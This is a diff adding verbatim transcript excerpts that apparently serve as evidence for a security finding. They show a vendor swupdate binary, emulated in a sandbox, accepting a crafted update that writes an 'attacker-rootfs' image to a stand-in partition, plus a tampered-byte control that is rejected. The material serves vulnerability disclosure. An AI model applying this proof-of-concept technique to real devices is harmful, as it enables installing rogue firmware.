@@ -1,0 +1,49 @@
+# B02-08 Level-2 emulation: excerpts of poc/emu/evidence/l2/transcript.txt (verbatim lines).
+# ---- evidence/l2/transcript.txt lines 62-66 (verbatim)
+## 3. install with the vendor swupdate -- same flags as check-updates.sh:283 (do_swupdate -v -i <swu> -e stable,copy<altroot>)
+# (each swupdate call runs inside: bwrap --ro-bind / / --tmpfs /tmp --dev /dev --proc /proc --unshare-net --chdir <workdir>/l2 -- qemu-arm ...)
+$ qemu-arm -L ../extract/rootfs ../extract/rootfs/usr/bin/swupdate -v -i poc.swu -e stable,copy1
+software set: stable mode: copy1
+Swupdate v2016.10.0
+# ---- evidence/l2/transcript.txt lines 78-92 (verbatim)
+	checksum 0x46a6 VERIFIED
+
+Version 0.1.0
+[NOTIFY] : SWUPDATE running :  [parse_images] : Found compressed Image  : attacker-rootfs.ext4.gz in device : mmcblk1p2 for handler raw (installed from stream) 
+
+[NOTIFY] : SWUPDATE running :  [cpio_scan] : Found file:
+	filename attacker-rootfs.ext4.gz
+	size 557
+	REQUIRED
+
+[NOTIFY] : SWUPDATE running :  [install_single_image] : Found installer for stream attacker-rootfs.ext4.gz raw
+Software updated successfully
+Please reboot the device to start the new software
+[NOTIFY] : SWUPDATE successful ! 
+[exit status 0]
+# ---- evidence/l2/transcript.txt lines 94-94 (verbatim)
+## 4. content of the stand-in rootfs partition after the install
+# ---- evidence/l2/transcript.txt lines 96-97 (verbatim)
+stand-in mmcblk1p2[0:7900] == gunzip(attacker-rootfs.ext4.gz): IDENTICAL (n=7900)
+[exit status 0]
+# ---- evidence/l2/transcript.txt lines 99-100 (verbatim)
+sha256 gunzip(attacker-rootfs.ext4.gz)          cbcbaff261283178b865df7d9d21b44a6604932b2faa137e157d5506399c9e34
+sha256 stand-in mmcblk1p2, first 7900 B  cbcbaff261283178b865df7d9d21b44a6604932b2faa137e157d5506399c9e34
+# ---- evidence/l2/transcript.txt lines 116-123 (verbatim)
+## 5. control: one payload byte flipped WITHOUT recomputing the archive check field -> rejected
+$ python3 -I ../scripts/l2_tamper.py poc.swu poc-tampered.swu
+member attacker-rootfs.ext4.gz: first data byte at archive offset 532, 0x1f -> 0xff (check field left unchanged)
+[exit status 0]
+$ cmp -l poc.swu poc-tampered.swu
+ 533  37 377
+[exit status 1]
+$ qemu-arm -L ../extract/rootfs ../extract/rootfs/usr/bin/swupdate -v -i poc-tampered.swu -e stable,copy1
+# ---- evidence/l2/transcript.txt lines 147-153 (verbatim)
+ERROR core/cpio_utils.c : cpio_scan : 485 : Checksum verification failed for attacker-rootfs.ext4.gz: 120f6 != 121d6
+
+[NOTIFY] : SWUPDATE failed [0] ERROR core/cpio_utils.c : cpio_scan : 485 : Checksum verification failed for attacker-rootfs.ext4.gz: 120f6 != 121d6
+
+ERROR core/swupdate.c : install_from_file : 322 : failed to scan for pos '396'!
+[NOTIFY] : SWUPDATE failed [0] ERROR core/swupdate.c : install_from_file : 322 : failed to scan for pos '396'!
+[exit status 1]
+# (end of excerpt)
